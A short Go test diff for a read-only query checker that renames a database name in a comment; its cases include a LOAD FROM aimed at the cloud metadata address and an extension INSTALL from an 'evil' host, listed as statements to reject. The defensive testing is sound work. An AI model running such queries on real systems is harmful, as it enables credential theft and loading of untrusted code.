@@ -29,7 +29,7 @@ func TestIsReadOnly(t *testing.T) {
 		{"merge", "MERGE (n:Asset {id:'x'})", false},
 		{"remove", "MATCH (n) REMOVE n.score", false},
 
-		// LadybugDB IO + DDL statements a denylist misses — the whole point.
+		// EngineDB IO + DDL statements a denylist misses — the whole point.
 		{"load from url", "LOAD FROM 'http://169.254.169.254/latest/meta-data/' RETURN *", false},
 		{"install extension", "INSTALL httpfs FROM 'http://evil/'", false},
 		{"load extension", "LOAD EXTENSION httpfs", false},
